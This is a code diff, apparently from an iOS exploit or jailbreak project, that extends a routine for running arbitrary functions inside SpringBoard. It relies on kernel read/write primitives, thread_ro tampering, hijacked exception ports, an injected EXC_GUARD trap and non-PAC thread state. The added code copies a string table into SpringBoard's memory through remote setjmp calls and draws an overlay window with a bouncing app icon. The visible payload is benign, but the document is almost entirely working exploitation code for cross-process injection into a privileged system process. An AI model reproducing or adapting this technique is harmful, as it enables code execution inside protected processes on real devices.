@@ -336,7 +336,8 @@ static BOOL RCPrepareCrossProcessExceptionReply(uint64_t kernelThread, uint64_t 
 
 // XNU installs and signs the action for the target thread_ro allocation.
 static BOOL RCSetExceptionPortWithTRODance(uint64_t selfTask, uint64_t targetTro, mach_port_t dummyThreadMach, uint64_t dummyThread, uint64_t dummyTro, exception_mask_t masks,
-                                           mach_port_t exceptionPort, const RCDuoTROPostWakePlan* postWake, BOOL* actionsMayBeInstalled, BOOL* dummyMutexSafe, krw_log_block_t logger, NSError** error) {
+                                           mach_port_t exceptionPort, const RCDuoTROPostWakePlan* postWake, BOOL* actionsMayBeInstalled, BOOL* dummyMutexSafe, krw_log_block_t logger,
+                                           NSError** error) {
     const RCDemoLayout* o = RCDemoCurrentLayout();
     pthread_t helperPthread = NULL, wakePthread = NULL;
     mach_port_t helperMach = MACH_PORT_NULL, wakeMach = MACH_PORT_NULL;
@@ -546,8 +547,10 @@ static BOOL RCDuoTranslateSharedCacheAddress(RCDuoAddressSpace* space, uint64_t 
 }
 
 static BOOL RCDuoRemoteDispatch(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending, BOOL* pendingActive,
-                                uint64_t function, const uint64_t* arguments, NSUInteger argumentCount, uint64_t* result, NSError** error, NSString* label) {
-    if (!*pendingActive || !function || argumentCount > 8) return RCFail(error, 160, [NSString stringWithFormat:@"invalid remote dispatch %@", label]);
+                                uint64_t function, const uint64_t* arguments, NSUInteger argumentCount, const uint64_t* savedRegisters, NSUInteger savedRegisterCount, uint64_t* result,
+                                NSError** error, NSString* label) {
+    if (!*pendingActive || !function || argumentCount > 8 || savedRegisterCount > 10 || (savedRegisterCount && !savedRegisters))
+        return RCFail(error, 160, [NSString stringWithFormat:@"invalid remote dispatch %@", label]);
     uint64_t targetFunction = 0;
     if (!RCDuoTranslateSharedCacheAddress(space, function, YES, &targetFunction, error, label)) {
         return NO;
@@ -559,6 +562,7 @@ static BOOL RCDuoRemoteDispatch(RCDuoAddressSpace* space, uint64_t targetThread,
     state.lr = UINT64_C(0x401);
     memset(state.x, 0, 8 * sizeof(state.x[0]));
     for (NSUInteger index = 0; index < argumentCount; ++index) state.x[index] = arguments[index];
+    for (NSUInteger index = 0; index < savedRegisterCount; ++index) state.x[19 + index] = savedRegisters[index];
     if (!RCPrepareCrossProcessExceptionReply(targetThread, targetOriginalOptions, label, error) || !RCReplyException(pending, &state, error, label)) {
         return NO;
     }
@@ -604,7 +608,7 @@ static BOOL RCDuoRemoteMessage(RCDuoAddressSpace* space, uint64_t targetThread, 
         receiver, RCDuoSelector(space, selector), a1, a2, a3, a4,
     };
     if (!arguments[1]) return RCFail(error, 165, [NSString stringWithFormat:@"selector translation failed for %s", selector]);
-    return RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, arguments, 2 + argumentCount, result, error,
+    return RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, arguments, 2 + argumentCount, NULL, 0, result, error,
                                [NSString stringWithFormat:@"objc:%s", selector]);
 }
 
@@ -621,35 +625,110 @@ static BOOL RCDuoEnableNoPtrauthThreadState(uint64_t targetThread, uint64_t orig
     return YES;
 }
 
+static BOOL RCAppendCString(char* table, size_t capacity, size_t* length, const char* string, size_t* offset) {
+    if (!string) return NO;
+    size_t size = strlen(string) + 1;
+    if (*length > capacity || size > capacity - *length) return NO;
+    *offset = *length;
+    memcpy(table + *length, string, size);
+    *length += size;
+    return YES;
+}
+
 static BOOL RCDuoRunOverlay(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending, BOOL* pendingActive,
                             krw_log_block_t logger, NSError** error) {
     uint64_t objcMsgSend = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "objc_msgSend");
+    uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+    uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
+    if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
     uint64_t difftimeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "difftime");
     uint64_t appClass = RCDuoClass(space, "UIApplication");
     uint64_t windowClass = RCDuoClass(space, "UIWindow");
     uint64_t colorClass = RCDuoClass(space, "UIColor");
-    if (!objcMsgSend || !difftimeFn || !appClass || !windowClass || !colorClass) return RCFail(error, 164, @"SpringBoard overlay symbols were unavailable");
-    uint64_t app = 0, windows = 0, host = 0, scene = 0;
-    uint64_t window = 0, color = 0;
-#define RC_MESSAGE(receiver, selector, count, a1, output) \
-    RCDuoRemoteMessage(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, receiver, selector, count, a1, 0, 0, 0, output, error)
-    if (!RC_MESSAGE(appClass, "sharedApplication", 0, 0, &app) || !RC_MESSAGE(app, "windows", 0, 0, &windows) || !RC_MESSAGE(windows, "firstObject", 0, 0, &host) ||
-        !RC_MESSAGE(host, "windowScene", 0, 0, &scene) || !scene || !RC_MESSAGE(windowClass, "alloc", 0, 0, &window) || !RC_MESSAGE(window, "initWithWindowScene:", 1, scene, &window) || !window ||
-        !RC_MESSAGE(colorClass, "systemIndigoColor", 0, 0, &color) || !color || !RC_MESSAGE(window, "setBackgroundColor:", 1, color, NULL) ||
-        !RC_MESSAGE(window, "setUserInteractionEnabled:", 1, 0, NULL)) {
-#undef RC_MESSAGE
-        return NO;
+    uint64_t imageClass = RCDuoClass(space, "UIImage");
+    uint64_t imageViewClass = RCDuoClass(space, "UIImageView");
+    uint64_t stringClass = RCDuoClass(space, "NSString");
+    uint64_t numberClass = RCDuoClass(space, "NSNumber");
+    uint64_t animationClass = RCDuoClass(space, "CABasicAnimation");
+    if (!objcMsgSend || !mallocFn || !setjmpFn || !difftimeFn || !appClass || !windowClass || !colorClass || !imageClass || !imageViewClass || !stringClass || !numberClass || !animationClass)
+        return RCFail(error, 164, @"SpringBoard overlay symbols were unavailable");
+
+    NSString* iconPath = [NSBundle.mainBundle pathForResource:@"AppIcon60x60@2x" ofType:@"png"];
+    if (!iconPath.length) return RCFail(error, 166, @"Terminus icon is missing from the app bundle");
+
+    enum { RCOverlayRegisterCount = 10, RCOverlayChunkSize = RCOverlayRegisterCount * sizeof(uint64_t), RCOverlayStringCapacity = 0x200, RCOverlayBufferSize = 0x400 };
+    char strings[RCOverlayStringCapacity] = {0};
+    size_t length = 0, pathOffset = 0, keyXOffset = 0, keyYOffset = 0, nameXOffset = 0, nameYOffset = 0;
+    if (!RCAppendCString(strings, sizeof(strings), &length, iconPath.fileSystemRepresentation, &pathOffset) || !RCAppendCString(strings, sizeof(strings), &length, "position.x", &keyXOffset) ||
+        !RCAppendCString(strings, sizeof(strings), &length, "position.y", &keyYOffset) || !RCAppendCString(strings, sizeof(strings), &length, "bounce-x", &nameXOffset) ||
+        !RCAppendCString(strings, sizeof(strings), &length, "bounce-y", &nameYOffset)) {
+        return RCFail(error, 166, @"Terminus overlay string table is too large");
     }
-#undef RC_MESSAGE
+
+    uint64_t arguments[8] = {RCOverlayBufferSize};
+    uint64_t buffer = 0;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, arguments, 1, NULL, 0, &buffer, error, @"overlay-malloc") || !buffer)
+        return NO;
+    /* SpringBoard owns this 1 KiB buffer for the overlay lifetime. setjmp
+     * copies each 80-byte string-table chunk from x19-x28 into that buffer. */
+    for (size_t offset = 0; offset < length; offset += RCOverlayChunkSize) {
+        uint64_t savedRegisters[RCOverlayRegisterCount] = {0};
+        size_t amount = MIN(sizeof(savedRegisters), length - offset);
+        memcpy(savedRegisters, strings + offset, amount);
+        arguments[0] = buffer + offset;
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, arguments, 1, savedRegisters, 10, NULL, error, @"overlay-copy"))
+            return NO;
+    }
+
+    uint64_t app = 0, windows = 0, host = 0, scene = 0;
+    uint64_t window = 0, color = 0, path = 0, image = 0, imageView = 0, layer = 0;
+#define RC_MESSAGE(receiver, selector, count, a1, a2, output) \
+    RCDuoRemoteMessage(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, receiver, selector, count, a1, a2, 0, 0, output, error)
+    if (!RC_MESSAGE(appClass, "sharedApplication", 0, 0, 0, &app) || !RC_MESSAGE(app, "windows", 0, 0, 0, &windows) || !RC_MESSAGE(windows, "firstObject", 0, 0, 0, &host) ||
+        !RC_MESSAGE(host, "windowScene", 0, 0, 0, &scene) || !scene || !RC_MESSAGE(windowClass, "alloc", 0, 0, 0, &window) || !RC_MESSAGE(window, "initWithWindowScene:", 1, scene, 0, &window) ||
+        !window || !RC_MESSAGE(colorClass, "systemIndigoColor", 0, 0, 0, &color) || !color || !RC_MESSAGE(window, "setBackgroundColor:", 1, color, 0, NULL) ||
+        !RC_MESSAGE(window, "setUserInteractionEnabled:", 1, 0, 0, NULL) || !RC_MESSAGE(stringClass, "stringWithUTF8String:", 1, buffer + pathOffset, 0, &path) || !path ||
+        !RC_MESSAGE(imageClass, "imageWithContentsOfFile:", 1, path, 0, &image) || !image)
+        return NO;
+
+    uint64_t cgImage = 0, scaledImage = 0;
+    arguments[0] = 2;
+    arguments[1] = 0;
+    if (!RC_MESSAGE(image, "CGImage", 0, 0, 0, &cgImage) || !cgImage ||
+        !RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, difftimeFn, arguments, 2, NULL, 0, NULL, error, @"icon-scale") ||
+        !RC_MESSAGE(imageClass, "imageWithCGImage:scale:orientation:", 2, cgImage, 0, &scaledImage) || !scaledImage || !RC_MESSAGE(imageViewClass, "alloc", 0, 0, 0, &imageView) ||
+        !RC_MESSAGE(imageView, "initWithImage:", 1, scaledImage, 0, &imageView) || !imageView || !RC_MESSAGE(window, "addSubview:", 1, imageView, 0, NULL) ||
+        !RC_MESSAGE(imageView, "layer", 0, 0, 0, &layer) || !layer)
+        return NO;
+
+    BOOL (^addBounce)(size_t, size_t, int, int, uint64_t) = ^BOOL(size_t keyOffset, size_t nameOffset, int from, int to, uint64_t duration) {
+      uint64_t key = 0, name = 0, animation = 0, fromValue = 0, toValue = 0;
+      if (!RC_MESSAGE(stringClass, "stringWithUTF8String:", 1, buffer + keyOffset, 0, &key) || !RC_MESSAGE(stringClass, "stringWithUTF8String:", 1, buffer + nameOffset, 0, &name) ||
+          !RC_MESSAGE(animationClass, "animationWithKeyPath:", 1, key, 0, &animation) || !animation || !RC_MESSAGE(numberClass, "numberWithInt:", 1, (uint64_t)from, 0, &fromValue) ||
+          !RC_MESSAGE(numberClass, "numberWithInt:", 1, (uint64_t)to, 0, &toValue) || !key || !name || !fromValue || !toValue)
+          return NO;
+      if (!RC_MESSAGE(animation, "setFromValue:", 1, fromValue, 0, NULL) || !RC_MESSAGE(animation, "setToValue:", 1, toValue, 0, NULL)) return NO;
+      uint64_t durationArguments[2] = {duration, 0};
+      uint64_t repeatArguments[2] = {1000000000, 0};
+      return RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, difftimeFn, durationArguments, 2, NULL, 0, NULL, error, @"bounce-duration") &&
+             RC_MESSAGE(animation, "setDuration:", 0, 0, 0, NULL) &&
+             RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, difftimeFn, repeatArguments, 2, NULL, 0, NULL, error, @"bounce-repeat") &&
+             RC_MESSAGE(animation, "setRepeatDuration:", 0, 0, 0, NULL) && RC_MESSAGE(animation, "setAutoreverses:", 1, 1, 0, NULL) &&
+             RC_MESSAGE(layer, "addAnimation:forKey:", 2, animation, name, NULL);
+    };
+    if (!addBounce(keyXOffset, nameXOffset, 50, 325, 2) || !addBounce(keyYOffset, nameYOffset, 50, 617, 3)) return NO;
+
     /* difftime returns the window level in floating-point register d0.
      * The following Objective-C call consumes that value without changing it. */
-    uint64_t arguments[2] = {1000000, 0};
-    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, difftimeFn, arguments, 2, NULL, error, @"window-level") ||
+    arguments[0] = 1000000;
+    arguments[1] = 0;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, difftimeFn, arguments, 2, NULL, 0, NULL, error, @"window-level") ||
         !RCDuoRemoteMessage(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, window, "setWindowLevel:", 0, 0, 0, 0, 0, NULL, error) ||
         !RCDuoRemoteMessage(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, objcMsgSend, window, "setHidden:", 1, 0, 0, 0, 0, NULL, error)) {
         return NO;
     }
-    RCLog(logger, @"RC DUO CALL overlay=PASS window=0x%016llx color=indigo", window);
+#undef RC_MESSAGE
+    RCLog(logger, @"RC DUO CALL overlay=PASS window=0x%016llx icon=bouncing-terminus", window);
     return YES;
 }
 static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
@@ -807,8 +886,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     if (!RCWaitException(exceptionPort, &pending, 10000, &operationError, @"SpringBoard EXC_GUARD")) goto cleanup;
     pendingActive = YES;
     if (!RCExceptionIsInjectedGuard(&pending, guardCode)) {
-        operationError = RCError(65, [NSString stringWithFormat:@"first trap was not the injected EXC_GUARD: exception=%u code=0x%016llx", pending.exception,
-                                                               pending.codeCount ? pending.code[0] : 0]);
+        operationError = RCError(65, [NSString stringWithFormat:@"first trap was not the injected EXC_GUARD: exception=%u code=0x%016llx", pending.exception, pending.codeCount ? pending.code[0] : 0]);
         goto cleanup;
     }
     if (!RCDuoWorkerIOTRORestore(&gRCDuoWorkerIO, &operationError)) goto cleanup;
@@ -822,11 +900,11 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         goto cleanup;
     }
     uint64_t remotePID = 0;
-    BOOL getpidPassed = RCDuoRemoteDispatch(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, (uint64_t)(uintptr_t)getpidSymbol, NULL, 0,
-                                             &remotePID, &operationError, @"getpid");
+    BOOL getpidPassed = RCDuoRemoteDispatch(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, (uint64_t)(uintptr_t)getpidSymbol, NULL, 0, NULL, 0,
+                                            &remotePID, &operationError, @"getpid");
     pid_t observedPID = (pid_t)remotePID;
-    BOOL overlayPassed = getpidPassed && observedPID == springBoardPID &&
-                         RCDuoRunOverlay(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, logger, &operationError);
+    BOOL overlayPassed =
+        getpidPassed && observedPID == springBoardPID && RCDuoRunOverlay(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, logger, &operationError);
     if (getpidPassed && observedPID != springBoardPID && !operationError) {
         operationError = RCError(46, [NSString stringWithFormat:@"remote getpid returned %d, expected %d", observedPID, springBoardPID]);
     }
@@ -876,8 +954,8 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         if (liveActions != 0) {
             BOOL clearMayHaveChangedActions = NO;
             BOOL clearDummyMutexSafe = YES;
-            if (!RCSetExceptionPortWithTRODance(selfTask, liveTargetTro, dummyThreadMach, dummyThread, liveDummyTro, masks, MACH_PORT_NULL, NULL, &clearMayHaveChangedActions,
-                                                &clearDummyMutexSafe, logger, &operationError)) {
+            if (!RCSetExceptionPortWithTRODance(selfTask, liveTargetTro, dummyThreadMach, dummyThread, liveDummyTro, masks, MACH_PORT_NULL, NULL, &clearMayHaveChangedActions, &clearDummyMutexSafe,
+                                                logger, &operationError)) {
                 if (!clearDummyMutexSafe) dummyMutexSafe = NO;
                 goto cleanup;
             }
